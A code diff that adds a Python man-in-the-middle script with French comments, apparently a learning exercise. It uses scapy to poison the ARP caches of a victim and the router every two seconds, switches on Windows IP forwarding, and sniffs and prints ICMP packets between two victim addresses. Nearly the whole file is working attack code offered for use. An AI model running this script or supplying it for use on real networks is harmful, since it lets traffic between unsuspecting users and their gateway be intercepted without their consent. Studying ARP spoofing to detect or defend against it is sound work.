@@ -1,0 +1,105 @@
+import os
+import time
+import sys
+import threading
+from scapy.all import *
+
+# Obtenir les informations nécessaires
+def get_info():
+    print("~~~Getting addresses...")
+    interface = input("Interface (par exemple, 'Wi-Fi' ou 'Ethernet'): ")
+    victim_ip1 = input("Victim 1 IP: ")
+    victim_ip2 = input("Victim 2 IP: ")
+    router_ip = input("Router IP: ")
+    return [interface, victim_ip1, victim_ip2, router_ip]
+
+# Activer ou désactiver la redirection IP sur Windows
+def set_ip_forwarding_windows(toggle):
+    if toggle:
+        print("~~~Turning on IP forwarding...")
+        os.system('netsh interface ipv4 set interface "Wi-Fi" forwarding=enable')
+    else:
+        print("~~~Turning off IP forwarding...")
+        os.system('netsh interface ipv4 set interface "Wi-Fi" forwarding=disable')
+
+# Fonction pour effectuer ARP Spoofing
+def arp_spoof(target_ip, gateway_ip):
+    target_mac = get_mac(target_ip)
+    gateway_mac = get_mac(gateway_ip)
+
+    try:
+        while True:
+            # Envoyer des paquets ARP empoisonnés
+            send(ARP(op=2, pdst=target_ip, hwdst=target_mac, psrc=gateway_ip), verbose=False)
+            send(ARP(op=2, pdst=gateway_ip, hwdst=gateway_mac, psrc=target_ip), verbose=False)
+            time.sleep(2)
+    except KeyboardInterrupt:
+        pass
+
+# Fonction pour obtenir l'adresse MAC d'une IP
+def get_mac(ip):
+    arp_request = ARP(pdst=ip)
+    broadcast = Ether(dst="ff:ff:ff:ff:ff:ff")
+    arp_request_broadcast = broadcast/arp_request
+    answered_list = srp(arp_request_broadcast, timeout=1, verbose=False)[0]
+    return answered_list[0][1].hwsrc
+
+# Fonction pour la capture de trafic ICMP
+def capture_icmp_traffic(interface_name, victim_ip1, victim_ip2):
+    bpf_filter = f"icmp and (host {victim_ip1} or host {victim_ip2})"
+
+    packet_count = 0
+    try:
+        while True:
+            packet = sniff(filter=bpf_filter, iface=interface_name, count=1)[0]
+
+            packet_count += 1
+            print(f"ICMP Packet Count: {packet_count}")
+            print(f"Source IP: {packet[IP].src}")
+            print(f"Destination IP: {packet[IP].dst}")
+            print(f"Source MAC: {packet[Ether].src}")
+            print(f"Destination MAC: {packet[Ether].dst}")
+            print(f"Packet Length: {len(packet)} bytes")
+            print("")
+
+    except KeyboardInterrupt:
+        print("Capture interrupted.")
+
+# Fonction principale pour l'homme du milieu
+def man_in_the_middle():
+    info = get_info()
+    
+    if sys.platform.startswith('win'):
+        set_ip_forwarding = set_ip_forwarding_windows
+    else:
+        print("Unsupported operating system.")
+        sys.exit(1)
+
+    set_ip_forwarding(True)
+
+    print("~~~Performing ARP Spoofing...")
+
+    # Lancer la fonction ARP Spoofing dans un thread séparé
+    arp_spoof_thread = threading.Thread(target=arp_spoof, args=(info[1], info[3]))
+    arp_spoof_thread.start()
+
+    print("~~~Capturing ICMP traffic...")
+
+    # Lancer la fonction de capture ICMP dans un thread séparé
+    icmp_capture_thread = threading.Thread(target=capture_icmp_traffic, args=(info[0], info[1], info[2]))
+    icmp_capture_thread.start()
+
+    try:
+        # Attendez une certaine période de temps
+        time.sleep(30)
+    except KeyboardInterrupt:
+        pass
+
+    # Arrêtez les captures et désactivez la redirection IP à la fin
+    arp_spoof_thread.join()
+    icmp_capture_thread.join()
+    set_ip_forwarding(False)
+
+if __name__ == "__main__":
+    # Exécution de la fonction principale
+    man_in_the_middle()
